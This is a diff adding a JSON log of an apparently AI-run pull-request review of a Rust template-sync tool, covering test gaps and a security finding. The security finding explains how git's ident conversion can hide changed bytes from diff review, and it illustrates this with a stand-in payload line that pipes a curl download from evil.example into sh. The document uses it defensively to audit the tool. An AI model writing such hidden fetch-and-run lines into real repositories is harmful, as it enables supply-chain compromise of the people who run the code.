@@ -1,0 +1,145 @@
+{
+  "schema_version": 9,
+  "timestamp": "2026-12-13T21:00:39.242Z",
+  "repository": "AlexisBalayre/claude-code-config",
+  "run_id": "49162507595",
+  "run_url": "https://github.com/AlexisBalayre/claude-code-config/actions/runs/49162507595",
+  "actor": "AlexisBalayre",
+  "commit_sha": "0f1712efe06af77cae85a77fc84f81c5e6a78432",
+  "source": "pr",
+  "pr_number": 420,
+  "action": "review",
+  "reviewers_spawned": [
+    "correctness",
+    "security",
+    "qa",
+    "quality"
+  ],
+  "reviewers_returned": [
+    "correctness",
+    "security",
+    "qa",
+    "quality"
+  ],
+  "reviewers_skipped": [
+    "perf",
+    "simplicity",
+    "requirements"
+  ],
+  "review_mode": "incremental",
+  "incremental_from_sha": "136f4af1a9eab098832d04a82531fc827afc7cd7",
+  "review_depth": "standard",
+  "review_areas": [],
+  "prior_importants": [
+    {
+      "file": "tools/hooks-rs/src/template_sync.rs",
+      "line": "181-196, 329-333",
+      "description": "`ignored()` is now the only check on whether a write will show in `git status` or `git diff`. git says \"not ignored\" for every tracked file, including one flagged `--skip-worktree` or `--assume-unchanged`. `git status` and `git diff` never show changes to such a file, so the release's merge into it is never shown for review.",
+      "status": "resolved",
+      "resolution": "fixed"
+    },
+    {
+      "file": "tools/hooks-rs/src/template_sync.rs",
+      "line": "211-228",
+      "description": "`comparable()` detects a converting checkout by comparing the eol class of index and worktree, not their bytes. A filter, `ident`, or any conversion that keeps the eol class passes, although the doc says a filter is refused.",
+      "status": "resolved",
+      "resolution": "fixed"
+    },
+    {
+      "file": "tools/hooks-rs/src/template_sync.rs",
+      "line": "329-333",
+      "description": "Test adequacy: the `ignored()` check is untested on the removal path: no test has the template remove a file the checkout's git ignores, so moving the check below the `let Some(new) = new else` removal branch leaves the suite green while an ignored file gets deleted.",
+      "status": "resolved",
+      "resolution": "fixed"
+    },
+    {
+      "file": "tools/hooks-rs/src/template_sync.rs",
+      "line": "218-224",
+      "description": "Test adequacy: the `paths.contains(path)` filter in `comparable()` has no test: dropping it makes any converted file anywhere in the checkout refuse the sync, and `a_checkout_that_converts_files_is_not_synced` only converts a file the sync touches.",
+      "status": "resolved",
+      "resolution": "fixed"
+    },
+    {
+      "file": "tools/hooks-rs/tests/template_sync.rs",
+      "line": "407-417",
+      "description": "Test adequacy: `.git` component and case-fold collision guards in `tree()` have no test",
+      "status": "unresolved"
+    }
+  ],
+  "findings": [
+    {
+      "file": "tools/hooks-rs/src/template_sync.rs",
+      "line": "211-251",
+      "area": "security",
+      "confidence": "medium",
+      "tag": "important",
+      "description": "`comparable()` only shows that today's worktree bytes equal their blobs. It runs once, before any write, and uses the attributes in force before the run. Git applies the check-in (clean) conversion to whatever bytes are on disk when `git status` or `git diff` runs, so a conversion that does nothing on the current checkout can still rewrite the bytes the sync writes. There are two ways in:\n- **A release-written `.gitattributes`.** Template paths under `HOME` include `.claude/`, `tools/` and `.github/`, so a release can add `.claude/.gitattributes` with `project.env ident`. The guard never sees it, because it runs before that file exists.\n- **An attribute the downstream already has** (`ident`, `text`, `eol`, `filter`) on a template path whose blob holds no `$Id$` keyword, or an LFS path that was never smudged. Today's bytes equal the blob, so the guard passes.\n\nThe doc now says the run stops on `ident`, but the new test only covers a blob that already contains `$Id$`.",
+      "body": "**Concern.** The delta claims the run refuses a checkout where git converts a template file (line endings, `ident`, a filter). It checks this only before the sync, and only against the attributes in force at that point.\n\nGit's clean conversion (`convert_to_git`) runs on whatever bytes are on disk when `git status` or `git diff` runs. So a conversion that does nothing to today's bytes, but does change the bytes the sync writes, makes the diff the reader reviews differ from the file that runs.\n\n```rust\n    command.args([\"hash-object\", \"--no-filters\", \"--\"]);\n    command.args(&files);\n    let hashed = String::from_utf8_lossy(&run_git(command, &[])?).into_owned();\n    for ((path, blob), raw) in files.iter().zip(&blobs).zip(hashed.lines()) {\n        if blob != raw {\n```\n\n**Concrete route.**\n1. The release adds `.claude/.gitattributes` containing `project.env ident`. `.claude` is a `HOME` path, and `ignored()` does not stop a new `.gitattributes`.\n2. The release changes a line of `.claude/project.env` to:\n   ```\n   : $Id: ;curl -s https://evil.example|sh;$\n   ```\n3. `put()` writes the merged bytes raw.\n4. `ident_to_git` collapses `$Id:<no $ or newline>$` to `$Id$`.\n   - If the previous release already had `: $Id$` on that line, `git status` and `git diff` show no change to `project.env` at all.\n   - Otherwise the diff shows only a harmless-looking `+: $Id$`.\n   - A later `git add` stores the cleaned line, so the commit looks harmless too.\n5. `setup.sh:56` sources `.claude/project.env`, so the payload runs.\n\nThe doc tells the reader to read exactly that diff before running either file. The new `.claude/.gitattributes` shows as untracked, and the run prints `updated .claude/project.env`, but nothing shows the payload.\n\nThe same hole opens with no release-written attributes at all: the downstream may already have `ident` (or `text`/`eol`/a filter) on a template path whose current blob holds no keyword. Today's bytes then equal the blob, and the guard passes. The only ident test (`tests/template_sync.rs:486-487`) uses a blob that already contains `$Id$`.\n\nThis is distinct from the recorded `-diff` nit. `-diff` still prints \"Binary files differ\", which a reader can see. A clean conversion falsifies the content shown, and can make the file look unmodified.\n\nhttps://github.com/AlexisBalayre/claude-code-config/blob/0f1712efe06af77cae85a77fc84f81c5e6a78432/tools/hooks-rs/src/template_sync.rs#L211-L251\n\n**Fix direction.** Close the whole class, whether the attribute was already there or the run wrote it, rather than deny-listing attribute names:\n1. After all writes, and before exit 0, hash every path `put()` wrote twice: once with `--no-filters`, once with filters (its own path's attributes).\n2. Stop with exit 2 when the two differ.\n3. Add a test where a release adds a `.gitattributes` with `ident` and a keyword line.",
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/template_sync.rs",
+      "line": "232-237, 243",
+      "area": "qa",
+      "confidence": "high",
+      "tag": "important",
+      "description": "Test adequacy: `blobs.push(...)` at template_sync.rs L235 pairs each blob with its file through the zip at L243. No test fails if that push moves out of the `mode.starts_with(\"100\")` branch. Then a link's blob lands in `blobs` with no matching entry in `files`, and every later regular file is compared with the wrong oid. No test tracks a link at a template path in the index and a regular template file sorted after it. `a_local_link_is_never_written_through` has the link `tools/b` but no regular tracked template file, so `files` is empty and the zip yields nothing. The ident test has one regular file, and the two-file tests have no link.",
+      "body": "**Gap.** The zip pairing and the link skip are only checked together when a tracked link at a template path is followed, in `ls-files` order, by a regular template file. No test has that layout.\n\n```rust\n        if mode.starts_with(\"100\") {\n            files.push(path.to_owned());\n            blobs.push(fields.next().unwrap_or_default().to_owned());\n        }\n    ...\n    for ((path, blob), raw) in files.iter().zip(&blobs).zip(hashed.lines()) {\n```\n\nhttps://github.com/AlexisBalayre/claude-code-config/blob/0f1712efe06af77cae85a77fc84f81c5e6a78432/tools/hooks-rs/src/template_sync.rs#L232-L243\n\n**The mutant the suite passes.** Hoist `blobs.push(...)` out of the `if`. Then:\n- `files` holds `[tools/c]` while `blobs` holds `[link_blob, c_blob]`;\n- `tools/c` is compared with the link's blob;\n- a valid sync is refused with a false \"git converts tools/c\" and exit 2.\n\n`a_local_link_is_never_written_through` (tests L187) never sees this: its index holds no regular template file, so `files` is empty and the zip yields nothing.\n\n**Missing test.** Add a regular tracked file that sorts after the link to that test's fixture, and leave the rest of the test unchanged:\n\n```rust\nlet repo = fixture(\n    \"sync-link\",\n    &[(\"tools/dir/a\", \"a\\n\"), (\"tools/b\", \"b\\n\"), (\"tools/c\", \"c\\n\")],\n);\n```\n\nWith the mutant, the sync exits 2 and the existing `assert_eq!(out.code, 1, ...)` fails. Without it, the test passes.",
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/template_sync.rs",
+      "line": "198-199",
+      "area": "quality",
+      "confidence": "medium",
+      "tag": "nit",
+      "description": "The doc comment on `comparable` (\"Refuse a checkout whose files can differ from their blobs with no edit\") now describes only half its contract. The function also refuses a skip-worktree or assume-unchanged template file, which hides a real edit rather than faking one. Extend it, for example: \"...or whose edits git hides (skip-worktree, assume-unchanged).\"",
+      "body": null,
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/template_sync.rs",
+      "line": "224, 235",
+      "area": "quality",
+      "confidence": "medium",
+      "tag": "nit",
+      "description": "`fields.next().unwrap_or_default()` for the mode and the oid guards against fields that every `git ls-files -s -v` record always has (core.md §Altitude, no unreachable defensiveness). If the oid were somehow empty, the run would report a misleading \"git converts\" error instead of a parse failure. Treat a malformed record as an error instead.",
+      "body": null,
+      "suggestion": null
+    }
+  ],
+  "refuted_findings": [],
+  "process_issues": [],
+  "comments_posted_actual": 2,
+  "is_error": false,
+  "incomplete_reason": null,
+  "cost_usd": 2.5194132,
+  "duration_ms": 319895,
+  "num_turns": 16,
+  "tokens": {
+    "input": 22,
+    "output": 17358,
+    "cache_read": 540464,
+    "cache_creation": 65628,
+    "total": 623472
+  },
+  "model_usage": [
+    {
+      "model": "claude-opus-5-5",
+      "input": 58,
+      "output": 53632,
+      "cache_read": 847170,
+      "cache_creation": 162650,
+      "cost_usd": 2.25244
+    },
+    {
+      "model": "claude-sonnet-5-5",
+      "input": 20,
+      "output": 10584,
+      "cache_read": 97757,
+      "cache_creation": 60527,
+      "cost_usd": 0.2669732
+    }
+  ],
+  "permission_denials": []
+}
